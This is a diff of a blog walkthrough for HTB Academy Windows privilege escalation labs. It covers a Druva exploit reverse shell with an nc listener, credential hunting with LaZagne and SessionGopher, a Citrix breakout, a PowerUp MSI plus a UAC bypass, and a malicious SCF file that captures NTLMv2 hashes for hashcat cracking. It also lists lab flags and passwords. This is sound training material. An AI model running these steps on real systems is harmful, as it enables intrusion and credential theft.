 ![Figure 53.3 — Lab execution and output verification (Page 53)](/assets/images/posts/htb-academy/windows-privilege-escalation/p053_03.jpg)
-*_Figure 53.3 — Lab execution and output verification (Page 53)_*
+*Figure 53.3 — Lab execution and output verification (Page 53)*
 
 
 When attempting to enter the 'Administrator' folder, we will be prompted with
@@ -1507,13 +1622,13 @@ Enter continue, we will get access.
 And then all we have left to do is to open the flag within the 'Desktop' folder.
 
 ![Figure 54.1 — Lab execution and output verification (Page 54)](/assets/images/posts/htb-academy/windows-privilege-escalation/p054_01.jpg)
-*_Figure 54.1 — Lab execution and output verification (Page 54)_*
+*Figure 54.1 — Lab execution and output verification (Page 54)*
 
 ![Figure 54.2 — Lab execution and output verification (Page 54)](/assets/images/posts/htb-academy/windows-privilege-escalation/p054_02.jpg)
-*_Figure 54.2 — Lab execution and output verification (Page 54)_*
+*Figure 54.2 — Lab execution and output verification (Page 54)*
 
 ![Figure 54.3 — Lab execution and output verification (Page 54)](/assets/images/posts/htb-academy/windows-privilege-escalation/p054_03.jpg)
-*_Figure 54.3 — Lab execution and output verification (Page 54)_*
+*Figure 54.3 — Lab execution and output verification (Page 54)*
 
 
 ### Vulnerable Services
@@ -1543,17 +1658,21 @@ exploit, the exploit is built-in, in the target machine on 'C:\Tools' as 'Druva.
 Now, the service itself is used for 'Druva inSync simplifies backup, archival,
 compliance, and device management', and on default is running on port 6064.
 We can confirm that with the sequence of commands:
+
+```bash
 netstat -ano | findstr 6064
+```
+
 to determine the process that uses port 6064:
 
-We have PID 3456 listening, lets investigate it with the command:
+We have PID 3456 listening, let's investigate it with the command:
 get-process -Id 3456
 
 ![Figure 55.1 — Lab execution and output verification (Page 55)](/assets/images/posts/htb-academy/windows-privilege-escalation/p055_01.jpg)
-*_Figure 55.1 — Lab execution and output verification (Page 55)_*
+*Figure 55.1 — Lab execution and output verification (Page 55)*
 
 ![Figure 55.2 — Lab execution and output verification (Page 55)](/assets/images/posts/htb-academy/windows-privilege-escalation/p055_02.jpg)
-*_Figure 55.2 — Lab execution and output verification (Page 55)_*
+*Figure 55.2 — Lab execution and output verification (Page 55)*
 
 
 #### Technical Methodology & Exploit Execution:
@@ -1566,21 +1685,21 @@ reverse shell.
 And on the built-in 'Druva.ps1' exploit on 'C:\Tools' – in here:
 
 ![Figure 56.1 — Lab execution and output verification (Page 56)](/assets/images/posts/htb-academy/windows-privilege-escalation/p056_01.jpg)
-*_Figure 56.1 — Lab execution and output verification (Page 56)_*
+*Figure 56.1 — Lab execution and output verification (Page 56)*
 
 ![Figure 56.2 — Lab execution and output verification (Page 56)](/assets/images/posts/htb-academy/windows-privilege-escalation/p056_02.jpg)
-*_Figure 56.2 — Lab execution and output verification (Page 56)_*
+*Figure 56.2 — Lab execution and output verification (Page 56)*
 
 ![Figure 56.3 — Lab execution and output verification (Page 56)](/assets/images/posts/htb-academy/windows-privilege-escalation/p056_03.jpg)
-*_Figure 56.3 — Lab execution and output verification (Page 56)_*
+*Figure 56.3 — Lab execution and output verification (Page 56)*
 
 ![Figure 56.4 — Lab execution and output verification (Page 56)](/assets/images/posts/htb-academy/windows-privilege-escalation/p056_04.jpg)
-*_Figure 56.4 — Lab execution and output verification (Page 56)_*
+*Figure 56.4 — Lab execution and output verification (Page 56)*
 
 
 We will place our attacking IP for python temporary server, and port 8080 for
 that purpose.
-Now, Lets initiate nc listener on the attacking pwnbox, port 4444:
+Now, Let's initiate nc listener on the attacking pwnbox, port 4444:
 ```bash
 nc -lnvp 4444
 ```
@@ -1597,26 +1716,26 @@ machine:
 .\Druva.ps1
 And we have a shell!
 
-Lets cat the flag within 'VulServices' folder:
+Let's cat the flag within 'VulServices' folder:
 ```bash
 cat C:\Users\Administrator\Desktop\VulServices\flag.txt
 ```
 *the command's background color is sea-blue as it is powershell. *
 
 ![Figure 57.1 — Lab execution and output verification (Page 57)](/assets/images/posts/htb-academy/windows-privilege-escalation/p057_01.jpg)
-*_Figure 57.1 — Lab execution and output verification (Page 57)_*
+*Figure 57.1 — Lab execution and output verification (Page 57)*
 
 ![Figure 57.2 — Lab execution and output verification (Page 57)](/assets/images/posts/htb-academy/windows-privilege-escalation/p057_02.jpg)
-*_Figure 57.2 — Lab execution and output verification (Page 57)_*
+*Figure 57.2 — Lab execution and output verification (Page 57)*
 
 ![Figure 57.3 — Lab execution and output verification (Page 57)](/assets/images/posts/htb-academy/windows-privilege-escalation/p057_03.jpg)
-*_Figure 57.3 — Lab execution and output verification (Page 57)_*
+*Figure 57.3 — Lab execution and output verification (Page 57)*
 
 ![Figure 57.4 — Lab execution and output verification (Page 57)](/assets/images/posts/htb-academy/windows-privilege-escalation/p057_04.jpg)
-*_Figure 57.4 — Lab execution and output verification (Page 57)_*
+*Figure 57.4 — Lab execution and output verification (Page 57)*
 
 ![Figure 57.5 — Lab execution and output verification (Page 57)](/assets/images/posts/htb-academy/windows-privilege-escalation/p057_05.jpg)
-*_Figure 57.5 — Lab execution and output verification (Page 57)_*
+*Figure 57.5 — Lab execution and output verification (Page 57)*
 
 
 ### Credential Hunting
@@ -1643,13 +1762,13 @@ And for the output:
 After some scrolling to the end…
 
 ![Figure 58.1 — Lab execution and output verification (Page 58)](/assets/images/posts/htb-academy/windows-privilege-escalation/p058_01.png)
-*_Figure 58.1 — Lab execution and output verification (Page 58)_*
+*Figure 58.1 — Lab execution and output verification (Page 58)*
 
 ![Figure 58.2 — Lab execution and output verification (Page 58)](/assets/images/posts/htb-academy/windows-privilege-escalation/p058_02.jpg)
-*_Figure 58.2 — Lab execution and output verification (Page 58)_*
+*Figure 58.2 — Lab execution and output verification (Page 58)*
 
 ![Figure 58.3 — Lab execution and output verification (Page 58)](/assets/images/posts/htb-academy/windows-privilege-escalation/p058_03.jpg)
-*_Figure 58.3 — Lab execution and output verification (Page 58)_*
+*Figure 58.3 — Lab execution and output verification (Page 58)*
 
 
 > **Lab Question (Page 59)**: Connect as the bob user and practice decrypting the credentials in the pass.xml file. Submit the contents of the flag.txt on the desktop once you are done.
@@ -1664,24 +1783,27 @@ the command will display the lines which contains the word 'password'
 
 We can the line which containing the password's value amongst those lines.
 
-Question: Connect as the bob user and practice decrypting the credentials in
-the pass.xml file. Submit the contents of the flag.txt on the desktop once you
-are done.
-Answer: 3ncryt10n_w0nt_4llw@ys_s@v3_y0u
-Method: for this question we will RDP login with the provided credentials of
+> **Lab Question**: Connect as the bob user and practice decrypting the credentials in the pass.xml file. Submit the contents of the flag.txt on the desktop once you are done.
+>
+> **Flag / Answer**: `3ncryt10n_w0nt_4llw@ys_s@v3_y0u`
+{: .prompt-info }
+
+#### Technical Methodology & Exploit Execution:
+
+For this question we will RDP login with the provided credentials of
 'bob' to the target machine.
-While the flag can be just grabbed from the desktop,lets run the necessary
+While the flag can be just grabbed from the desktop,let's run the necessary
 commands on powershell anyway.
 First – here is 'pass.xml' within 'C:\Scripts':
 
 We have this encrypted password of 'bob'.
-Now – lets run the following powershell commands:
+Now – let's run the following powershell commands:
 
 ![Figure 59.1 — Lab execution and output verification (Page 59)](/assets/images/posts/htb-academy/windows-privilege-escalation/p059_01.jpg)
-*_Figure 59.1 — Lab execution and output verification (Page 59)_*
+*Figure 59.1 — Lab execution and output verification (Page 59)*
 
 ![Figure 59.2 — Lab execution and output verification (Page 59)](/assets/images/posts/htb-academy/windows-privilege-escalation/p059_02.jpg)
-*_Figure 59.2 — Lab execution and output verification (Page 59)_*
+*Figure 59.2 — Lab execution and output verification (Page 59)*
 
 
 $encryptedPassword = Import-Clixml -Path
@@ -1701,7 +1823,7 @@ user on the same computer they were created on.
 Either way the flag is on the user 'bob's desktop for the taking…
 
 ![Figure 60.1 — Lab execution and output verification (Page 60)](/assets/images/posts/htb-academy/windows-privilege-escalation/p060_01.jpg)
-*_Figure 60.1 — Lab execution and output verification (Page 60)_*
+*Figure 60.1 — Lab execution and output verification (Page 60)*
 
 
 ### Other Files
@@ -1717,10 +1839,12 @@ First, we will RDP login to our target windows machine with the
 provided credentials.
 Method 1: Now, running a systemwide search for 'password' will yield too
 many results, too much to work with.
-Lets search instead for the user itself – 'bob_adm'. We will search in 'C:\Users':
-Get-ChildItem -Path C:\Users -Recurse -ErrorAction
-SilentlyContinue -Force | Select-String -Pattern "bob_adm" -
-ErrorAction SilentlyContinue | ForEach-Object { $_; ""; }
+Let's search instead for the user itself – 'bob_adm'. We will search in 'C:\Users':
+
+```powershell
+Get-ChildItem -Path C:\Users -Recurse -ErrorAction SilentlyContinue -Force | Select-String -Pattern "bob_adm" -ErrorAction SilentlyContinue | ForEach-Object { $_; ""; }
+```
+
 The command will recursively search for the string 'bob_adm', in 'C:\Users',
 while disregarding error messages, and forcing search as well (searching hidden
 files and folders), and the last part 'ForEach-Object { $_; ""; }' is for create a
@@ -1737,18 +1861,17 @@ Method 2: within 'C:\Tools' there is a folder of 'PSSQLite', a collection of too
 that can be used to extract data from StickyNotes application:
 
 ![Figure 61.1 — Lab execution and output verification (Page 61)](/assets/images/posts/htb-academy/windows-privilege-escalation/p061_01.jpg)
-*_Figure 61.1 — Lab execution and output verification (Page 61)_*
+*Figure 61.1 — Lab execution and output verification (Page 61)*
 
 
-We will use the tool 'PSSQLite.psd1' – lets open powershell in that path, and
-```bash
-run the sequence of commands:
+We will use the tool 'PSSQLite.psd1' – let's open powershell in that path, and run the sequence of commands:
+```powershell
 Set-ExecutionPolicy Bypass -Scope Process
 ```
 Select 'A' for 'Yes to all' prompt (ignore the red note below):
 
 Then:
-```bash
+```powershell
 Import-Module .\PSSQLite.psd1
 ```
 Enter 'R' for 'Run once' for all prompts:
@@ -1758,21 +1881,23 @@ $db = 'C:\Users\htb-
 student\AppData\Local\Packages\Microsoft.MicrosoftStickyNote
 s_8wekyb3d8bbwe\LocalState\plum.sqlite'
 
-Invoke-SqliteQuery -Database $db -Query "SELECT Text FROM
-Note" | ft -wrap
+```powershell
+Invoke-SqliteQuery -Database $db -Query "SELECT Text FROM Note" | ft -wrap
+```
+
 Our result will be displayed:
 
 ![Figure 62.1 — Lab execution and output verification (Page 62)](/assets/images/posts/htb-academy/windows-privilege-escalation/p062_01.jpg)
-*_Figure 62.1 — Lab execution and output verification (Page 62)_*
+*Figure 62.1 — Lab execution and output verification (Page 62)*
 
 ![Figure 62.2 — Lab execution and output verification (Page 62)](/assets/images/posts/htb-academy/windows-privilege-escalation/p062_02.jpg)
-*_Figure 62.2 — Lab execution and output verification (Page 62)_*
+*Figure 62.2 — Lab execution and output verification (Page 62)*
 
 ![Figure 62.3 — Lab execution and output verification (Page 62)](/assets/images/posts/htb-academy/windows-privilege-escalation/p062_03.jpg)
-*_Figure 62.3 — Lab execution and output verification (Page 62)_*
+*Figure 62.3 — Lab execution and output verification (Page 62)*
 
 ![Figure 62.4 — Lab execution and output verification (Page 62)](/assets/images/posts/htb-academy/windows-privilege-escalation/p062_04.jpg)
-*_Figure 62.4 — Lab execution and output verification (Page 62)_*
+*Figure 62.4 — Lab execution and output verification (Page 62)*
 
 
 ### Further Credential Theft
@@ -1795,14 +1920,14 @@ dumps, various sysadmin tools, and internal password storage mechanisms (i.e., A
 Credman, DPAPI, LSA secrets, etc.). The tool can be used to run all modules, specific
 modules (such as databases), or against a particular piece of software (i.e., OpenVPN). The
 output can be saved to a standard text file or in JSON format. Let's take it for a spin.'
-Lets open powershell on 'C:\Tools', and run the command:
+Let's open powershell on 'C:\Tools', and run the command:
 .\lazagne.exe all
 
 
 Investigating further..
 
 ![Figure 63.1 — Lab execution and output verification (Page 63)](/assets/images/posts/htb-academy/windows-privilege-escalation/p063_01.png)
-*_Figure 63.1 — Lab execution and output verification (Page 63)_*
+*Figure 63.1 — Lab execution and output verification (Page 63)*
 
 
 > **Lab Question (Page 64)**: Which user has credentials stored for RDP access to the WEB01 host?
@@ -1823,10 +1948,10 @@ were able to obtain the login value 'amanda' to WEB01, among other results.
 *The powershell command 'cmd /c "cmdkey /list"' will also find the answer. *
 
 ![Figure 64.1 — Lab execution and output verification (Page 64)](/assets/images/posts/htb-academy/windows-privilege-escalation/p064_01.jpg)
-*_Figure 64.1 — Lab execution and output verification (Page 64)_*
+*Figure 64.1 — Lab execution and output verification (Page 64)*
 
 ![Figure 64.2 — Lab execution and output verification (Page 64)](/assets/images/posts/htb-academy/windows-privilege-escalation/p064_02.png)
-*_Figure 64.2 — Lab execution and output verification (Page 64)_*
+*Figure 64.2 — Lab execution and output verification (Page 64)*
 
 
 > **Lab Question (Page 65)**: Find and submit the password for the root user to access https://vc01.inlanefreight.local/ui/login
@@ -1843,33 +1968,38 @@ locally), we will run the command:
 And we will have the result:
 
 
-Question: Enumerate the host and find the password for ftp.ilfreight.local
-Answer: Ftpuser!
-Method: we will use the tool 'SessionGopher':
+> **Lab Question**: Enumerate the host and find the password for ftp.ilfreight.local
+>
+> **Flag / Answer**: `Ftpuser!`
+{: .prompt-info }
+
+#### Technical Methodology & Exploit Execution:
+
+We will use the tool 'SessionGopher':
 'We can use SessionGopher to extract saved PuTTY, WinSCP, FileZilla, SuperPuTTY, and
 RDP credentials. The tool is written in PowerShell and searches for and decrypts saved
 login information for remote access tools. It can be run locally or remotely. It searches
-the HKEY_USERS hive for all users who have logged into a domain-joined (or standalone)
+the HKEY_USERS hive for all users who have logged into a domain-joined (or standalone) host and searches for and decrypts any saved session information it can find. It can also be run to search drives for PuTTY private key files (.ppk), Remote Desktop (.rdp), and RSA
 ```bash
-host and searches for and decrypts any saved session information it can find. It can also be
-run to search drives for PuTTY private key files (.ppk), Remote Desktop (.rdp), and RSA
-```
 (.sdtid) files.'
+```
 We will run the commands:
-```bash
+```powershell
 Import-Module .\SessionGopher.ps1
 ```
 
+```powershell
 Invoke-SessionGopher -Target WINLPE-SRV01
+```
 
 ![Figure 65.1 — Lab execution and output verification (Page 65)](/assets/images/posts/htb-academy/windows-privilege-escalation/p065_01.jpg)
-*_Figure 65.1 — Lab execution and output verification (Page 65)_*
+*Figure 65.1 — Lab execution and output verification (Page 65)*
 
 
 And the password to the host 'ftp' will be found there.
 
 ![Figure 66.1 — Lab execution and output verification (Page 66)](/assets/images/posts/htb-academy/windows-privilege-escalation/p066_01.png)
-*_Figure 66.1 — Lab execution and output verification (Page 66)_*
+*Figure 66.1 — Lab execution and output verification (Page 66)*
 
 
 ### Citrix Breakout
@@ -1892,10 +2022,10 @@ Fire fox will be opened, in there -  we will go to the URL:
 `http://humongousretail.com/remote/`
 
 ![Figure 67.1 — Lab execution and output verification (Page 67)](/assets/images/posts/htb-academy/windows-privilege-escalation/p067_01.jpg)
-*_Figure 67.1 — Lab execution and output verification (Page 67)_*
+*Figure 67.1 — Lab execution and output verification (Page 67)*
 
 ![Figure 67.2 — Lab execution and output verification (Page 67)](/assets/images/posts/htb-academy/windows-privilege-escalation/p067_02.jpg)
-*_Figure 67.2 — Lab execution and output verification (Page 67)_*
+*Figure 67.2 — Lab execution and output verification (Page 67)*
 
 
 The loading might take some time…
@@ -1907,36 +2037,36 @@ download is complete, enter 'Continue':
 Then we will be presented with a login window:
 
 ![Figure 68.1 — Lab execution and output verification (Page 68)](/assets/images/posts/htb-academy/windows-privilege-escalation/p068_01.jpg)
-*_Figure 68.1 — Lab execution and output verification (Page 68)_*
+*Figure 68.1 — Lab execution and output verification (Page 68)*
 
 ![Figure 68.2 — Lab execution and output verification (Page 68)](/assets/images/posts/htb-academy/windows-privilege-escalation/p068_02.jpg)
-*_Figure 68.2 — Lab execution and output verification (Page 68)_*
+*Figure 68.2 — Lab execution and output verification (Page 68)*
 
 ![Figure 68.3 — Lab execution and output verification (Page 68)](/assets/images/posts/htb-academy/windows-privilege-escalation/p068_03.jpg)
-*_Figure 68.3 — Lab execution and output verification (Page 68)_*
+*Figure 68.3 — Lab execution and output verification (Page 68)*
 
 ![Figure 68.4 — Lab execution and output verification (Page 68)](/assets/images/posts/htb-academy/windows-privilege-escalation/p068_04.jpg)
-*_Figure 68.4 — Lab execution and output verification (Page 68)_*
+*Figure 68.4 — Lab execution and output verification (Page 68)*
 
 
 The credentials are:
 'Username: pmorgan
 Password: Summer1Summer!
 Domain: htb.local'
-When sucsessfully logged in, we will be shown this box 'Default' – click it:
+When successfully logged in, we will be shown this box 'Default' – click it:
 
 A launch file will be downloaded:
 
-Ok lets go to downloads, extract the installation tar.gz file:
+Ok let's go to downloads, extract the installation tar.gz file:
 
 ![Figure 69.1 — Lab execution and output verification (Page 69)](/assets/images/posts/htb-academy/windows-privilege-escalation/p069_01.jpg)
-*_Figure 69.1 — Lab execution and output verification (Page 69)_*
+*Figure 69.1 — Lab execution and output verification (Page 69)*
 
 ![Figure 69.2 — Lab execution and output verification (Page 69)](/assets/images/posts/htb-academy/windows-privilege-escalation/p069_02.png)
-*_Figure 69.2 — Lab execution and output verification (Page 69)_*
+*Figure 69.2 — Lab execution and output verification (Page 69)*
 
 ![Figure 69.3 — Lab execution and output verification (Page 69)](/assets/images/posts/htb-academy/windows-privilege-escalation/p069_03.png)
-*_Figure 69.3 — Lab execution and output verification (Page 69)_*
+*Figure 69.3 — Lab execution and output verification (Page 69)*
 
 
 And when extracted – we hit the launch file:
@@ -1944,13 +2074,13 @@ And when extracted – we hit the launch file:
 When ready, we will have this window:
 
 The real windows target machine, which is windows 7 – is ready.
-Lets open the file explorer, when we go to 'Computer':
+Let's open the file explorer, when we go to 'Computer':
 
 ![Figure 70.1 — Lab execution and output verification (Page 70)](/assets/images/posts/htb-academy/windows-privilege-escalation/p070_01.jpg)
-*_Figure 70.1 — Lab execution and output verification (Page 70)_*
+*Figure 70.1 — Lab execution and output verification (Page 70)*
 
 ![Figure 70.2 — Lab execution and output verification (Page 70)](/assets/images/posts/htb-academy/windows-privilege-escalation/p070_02.jpg)
-*_Figure 70.2 — Lab execution and output verification (Page 70)_*
+*Figure 70.2 — Lab execution and output verification (Page 70)*
 
 
 We see there are no drives.
@@ -1961,17 +2091,17 @@ Neither attempting to enter the path manually:
 Well what we do have? Paint.
 
 ![Figure 71.1 — Lab execution and output verification (Page 71)](/assets/images/posts/htb-academy/windows-privilege-escalation/p071_01.jpg)
-*_Figure 71.1 — Lab execution and output verification (Page 71)_*
+*Figure 71.1 — Lab execution and output verification (Page 71)*
 
 ![Figure 71.2 — Lab execution and output verification (Page 71)](/assets/images/posts/htb-academy/windows-privilege-escalation/p071_02.png)
-*_Figure 71.2 — Lab execution and output verification (Page 71)_*
+*Figure 71.2 — Lab execution and output verification (Page 71)*
 
 ![Figure 71.3 — Lab execution and output verification (Page 71)](/assets/images/posts/htb-academy/windows-privilege-escalation/p071_03.png)
-*_Figure 71.3 — Lab execution and output verification (Page 71)_*
+*Figure 71.3 — Lab execution and output verification (Page 71)*
 
 
-The MS paint interacts with the file system, includes the C:\ drive, lets use that.
-On paint, lets select 'File → Open':
+The MS paint interacts with the file system, includes the C:\ drive, let's use that.
+On paint, let's select 'File → Open':
 
 
 Now, in here we can enter to the File name the UNC (Universal naming
@@ -1979,13 +2109,13 @@ convention) path: '\\127.0.0.1\c$\users\pmorgan' (its like when used in smb
 service or other cases), and on the selection box to the right select 'All Files':
 
 ![Figure 72.1 — Lab execution and output verification (Page 72)](/assets/images/posts/htb-academy/windows-privilege-escalation/p072_01.jpg)
-*_Figure 72.1 — Lab execution and output verification (Page 72)_*
+*Figure 72.1 — Lab execution and output verification (Page 72)*
 
 ![Figure 72.2 — Lab execution and output verification (Page 72)](/assets/images/posts/htb-academy/windows-privilege-escalation/p072_02.jpg)
-*_Figure 72.2 — Lab execution and output verification (Page 72)_*
+*Figure 72.2 — Lab execution and output verification (Page 72)*
 
 ![Figure 72.3 — Lab execution and output verification (Page 72)](/assets/images/posts/htb-academy/windows-privilege-escalation/p072_03.png)
-*_Figure 72.3 — Lab execution and output verification (Page 72)_*
+*Figure 72.3 — Lab execution and output verification (Page 72)*
 
 
 Then select enter:
@@ -1993,13 +2123,13 @@ Then select enter:
 We go to Downloads, right click on the flag, select 'Open with → Notepad':
 
 ![Figure 73.1 — Lab execution and output verification (Page 73)](/assets/images/posts/htb-academy/windows-privilege-escalation/p073_01.jpg)
-*_Figure 73.1 — Lab execution and output verification (Page 73)_*
+*Figure 73.1 — Lab execution and output verification (Page 73)*
 
 ![Figure 73.2 — Lab execution and output verification (Page 73)](/assets/images/posts/htb-academy/windows-privilege-escalation/p073_02.jpg)
-*_Figure 73.2 — Lab execution and output verification (Page 73)_*
+*Figure 73.2 — Lab execution and output verification (Page 73)*
 
 ![Figure 73.3 — Lab execution and output verification (Page 73)](/assets/images/posts/htb-academy/windows-privilege-escalation/p073_03.png)
-*_Figure 73.3 — Lab execution and output verification (Page 73)_*
+*Figure 73.3 — Lab execution and output verification (Page 73)*
 
 
 > **Lab Question (Page 74)**: Submit the Administrator's flag from C:\Users\Administrator\Desktop
@@ -2009,7 +2139,7 @@ We go to Downloads, right click on the flag, select 'Open with → Notepad':
 
 #### Technical Methodology & Exploit Execution:
 
-before we be begin, lets remind we have 3 machines – the pwnbox,
+before we be begin, let's remind we have 3 machines – the pwnbox,
 the linux machine we RDP to (in this section it called 'ACADEMY-CITRIX-ATTCK'
 – we will refer it as 'ACA' in this solution), and the windows target machine we
 connected from the 'ACA'.
@@ -2025,16 +2155,16 @@ sudo /home/htb-student/.local/bin/smbserver.py -smb2support
 share $(pwd)
 ```
 we will also need the 'ACA' IP , it can be obtain with 'ifconfig'.
-Ok lets run the smb server:
+Ok let's run the smb server:
 
 Now to the windows machine → paint → File → Open, enter on 'File name':
 '\\10.13.38.95\share' and on the select box to the right 'All Files':
 
 ![Figure 74.1 — Lab execution and output verification (Page 74)](/assets/images/posts/htb-academy/windows-privilege-escalation/p074_01.jpg)
-*_Figure 74.1 — Lab execution and output verification (Page 74)_*
+*Figure 74.1 — Lab execution and output verification (Page 74)*
 
 ![Figure 74.2 — Lab execution and output verification (Page 74)](/assets/images/posts/htb-academy/windows-privilege-escalation/p074_02.jpg)
-*_Figure 74.2 — Lab execution and output verification (Page 74)_*
+*Figure 74.2 — Lab execution and output verification (Page 74)*
 
 
 We can not copy the files to the windows machine (due to the file's explorer
@@ -2053,55 +2183,58 @@ powershell -ep bypass
 ```
 
 ![Figure 75.1 — Lab execution and output verification (Page 75)](/assets/images/posts/htb-academy/windows-privilege-escalation/p075_01.png)
-*_Figure 75.1 — Lab execution and output verification (Page 75)_*
+*Figure 75.1 — Lab execution and output verification (Page 75)*
 
 ![Figure 75.2 — Lab execution and output verification (Page 75)](/assets/images/posts/htb-academy/windows-privilege-escalation/p075_02.jpg)
-*_Figure 75.2 — Lab execution and output verification (Page 75)_*
+*Figure 75.2 — Lab execution and output verification (Page 75)*
 
 ![Figure 75.3 — Lab execution and output verification (Page 75)](/assets/images/posts/htb-academy/windows-privilege-escalation/p075_03.png)
-*_Figure 75.3 — Lab execution and output verification (Page 75)_*
+*Figure 75.3 — Lab execution and output verification (Page 75)*
 
 
 Now we have powershell to 'pmorgan' desktop.
-Lets copy the files from 'ACA' to 'pmorgan' desktop:
+Let's copy the files from 'ACA' to 'pmorgan' desktop:
 xcopy "\\10.13.38.95\share\* " .\
 
 
 We run the commands:
-```bash
+```powershell
 Import-Module .\PowerUp.ps1
-```
 Write-UserAddMSI
+```
 This function facilitates the creation of an .msi file directly on the desktop:
 
 To install UserAdd.msi tool
 
-Lets run it:
+Let's run it:
 .\UserAdd.msi
 
 
-And we will be opened with 'add Users' box, lets create a user and add it to the
+And we will be opened with 'add Users' box, let's create a user and add it to the
 administrators group:
 
 ![Figure 76.1 — Lab execution and output verification (Page 76)](/assets/images/posts/htb-academy/windows-privilege-escalation/p076_01.png)
-*_Figure 76.1 — Lab execution and output verification (Page 76)_*
+*Figure 76.1 — Lab execution and output verification (Page 76)*
 
 ![Figure 76.2 — Lab execution and output verification (Page 76)](/assets/images/posts/htb-academy/windows-privilege-escalation/p076_02.png)
-*_Figure 76.2 — Lab execution and output verification (Page 76)_*
+*Figure 76.2 — Lab execution and output verification (Page 76)*
 
 ![Figure 76.3 — Lab execution and output verification (Page 76)](/assets/images/posts/htb-academy/windows-privilege-escalation/p076_03.png)
-*_Figure 76.3 — Lab execution and output verification (Page 76)_*
+*Figure 76.3 — Lab execution and output verification (Page 76)*
 
 ![Figure 76.4 — Lab execution and output verification (Page 76)](/assets/images/posts/htb-academy/windows-privilege-escalation/p076_04.png)
-*_Figure 76.4 — Lab execution and output verification (Page 76)_*
+*Figure 76.4 — Lab execution and output verification (Page 76)*
 
 ![Figure 76.5 — Lab execution and output verification (Page 76)](/assets/images/posts/htb-academy/windows-privilege-escalation/p076_05.png)
-*_Figure 76.5 — Lab execution and output verification (Page 76)_*
+*Figure 76.5 — Lab execution and output verification (Page 76)*
 
 
 #### Technical Methodology & Exploit Execution:
 
+```powershell
 runas /user:jonsnow powershell
+```
+
 we will be prompted for the password
 
 
@@ -2112,46 +2245,49 @@ But we can not take the flag just yet:
 Our access to the Administrator folder (and everything in it) is still denied.
 We will have to run the tool 'Bypass-UAC.ps1'.
 On the original terminal – we will copy the tool to 'C:\Users\public';
+
+```powershell
 cp .\Bypass-UAC.ps1 C:\Users\Public
+```
 
 ![Figure 77.1 — Lab execution and output verification (Page 77)](/assets/images/posts/htb-academy/windows-privilege-escalation/p077_01.png)
-*_Figure 77.1 — Lab execution and output verification (Page 77)_*
+*Figure 77.1 — Lab execution and output verification (Page 77)*
 
 ![Figure 77.2 — Lab execution and output verification (Page 77)](/assets/images/posts/htb-academy/windows-privilege-escalation/p077_02.png)
-*_Figure 77.2 — Lab execution and output verification (Page 77)_*
+*Figure 77.2 — Lab execution and output verification (Page 77)*
 
 ![Figure 77.3 — Lab execution and output verification (Page 77)](/assets/images/posts/htb-academy/windows-privilege-escalation/p077_03.png)
-*_Figure 77.3 — Lab execution and output verification (Page 77)_*
+*Figure 77.3 — Lab execution and output verification (Page 77)*
 
 ![Figure 77.4 — Lab execution and output verification (Page 77)](/assets/images/posts/htb-academy/windows-privilege-escalation/p077_04.png)
-*_Figure 77.4 — Lab execution and output verification (Page 77)_*
+*Figure 77.4 — Lab execution and output verification (Page 77)*
 
 ![Figure 77.5 — Lab execution and output verification (Page 77)](/assets/images/posts/htb-academy/windows-privilege-escalation/p077_05.png)
-*_Figure 77.5 — Lab execution and output verification (Page 77)_*
+*Figure 77.5 — Lab execution and output verification (Page 77)*
 
 
 Then on 'jonsnow' terminal we run the commands:
-```bash
+```powershell
 powershell -ep bypass
 Import-Module .\Bypass-UAC.ps1
 ```
 Bypass-UAC -Method UacMethodSysprep
 
 
-When executed, an administrator terminal shall be opened, lets cat the flag
+When executed, an administrator terminal shall be opened, let's cat the flag
 and output it to flag.txt file in 'pmorgan' Desktop:
 
 ![Figure 78.1 — Lab execution and output verification (Page 78)](/assets/images/posts/htb-academy/windows-privilege-escalation/p078_01.png)
-*_Figure 78.1 — Lab execution and output verification (Page 78)_*
+*Figure 78.1 — Lab execution and output verification (Page 78)*
 
 ![Figure 78.2 — Lab execution and output verification (Page 78)](/assets/images/posts/htb-academy/windows-privilege-escalation/p078_02.png)
-*_Figure 78.2 — Lab execution and output verification (Page 78)_*
+*Figure 78.2 — Lab execution and output verification (Page 78)*
 
 ![Figure 78.3 — Lab execution and output verification (Page 78)](/assets/images/posts/htb-academy/windows-privilege-escalation/p078_03.png)
-*_Figure 78.3 — Lab execution and output verification (Page 78)_*
+*Figure 78.3 — Lab execution and output verification (Page 78)*
 
 ![Figure 78.4 — Lab execution and output verification (Page 78)](/assets/images/posts/htb-academy/windows-privilege-escalation/p078_04.png)
-*_Figure 78.4 — Lab execution and output verification (Page 78)_*
+*Figure 78.4 — Lab execution and output verification (Page 78)*
 
 
 ### Interacting with Users
@@ -2167,7 +2303,7 @@ First, we will RDP login to the windows target machine with the
 provided credentials.
 We will create a malicious SCF (Shell Command File) file, and put it in a writable
 path, we will take our user's documents folder.
-First we will create it as txt file (lets call it test.txt), and put in it the script:
+First we will create it as txt file (let's call it test.txt), and put in it the script:
 [Shell]
 Command=2
 IconFile=\\`<attacker-IP>`\share\legit.ico
@@ -2184,10 +2320,10 @@ Once the malicious SCF File is in place within
 'C:\Users\htb-student\Documents',
 
 ![Figure 79.1 — Lab execution and output verification (Page 79)](/assets/images/posts/htb-academy/windows-privilege-escalation/p079_01.png)
-*_Figure 79.1 — Lab execution and output verification (Page 79)_*
+*Figure 79.1 — Lab execution and output verification (Page 79)*
 
 ![Figure 79.2 — Lab execution and output verification (Page 79)](/assets/images/posts/htb-academy/windows-privilege-escalation/p079_02.png)
-*_Figure 79.2 — Lab execution and output verification (Page 79)_*
+*Figure 79.2 — Lab execution and output verification (Page 79)*
 
 
 #### Technical Methodology & Exploit Execution:
@@ -2215,13 +2351,13 @@ need a wordlist, we will use rockyou wordlist to bruteforce the hash run the
 command:
 
 ![Figure 80.1 — Lab execution and output verification (Page 80)](/assets/images/posts/htb-academy/windows-privilege-escalation/p080_01.jpg)
-*_Figure 80.1 — Lab execution and output verification (Page 80)_*
+*Figure 80.1 — Lab execution and output verification (Page 80)*
 
 ![Figure 80.2 — Lab execution and output verification (Page 80)](/assets/images/posts/htb-academy/windows-privilege-escalation/p080_02.jpg)
-*_Figure 80.2 — Lab execution and output verification (Page 80)_*
+*Figure 80.2 — Lab execution and output verification (Page 80)*
 
 ![Figure 80.3 — Lab execution and output verification (Page 80)](/assets/images/posts/htb-academy/windows-privilege-escalation/p080_03.jpg)
-*_Figure 80.3 — Lab execution and output verification (Page 80)_*
+*Figure 80.3 — Lab execution and output verification (Page 80)*
 
 
 ```bash
@@ -2230,7 +2366,7 @@ hashcat -m 5600 hash.txt rockyou.txt
 (-m 5600 is for NTLMv2 hashes):
 
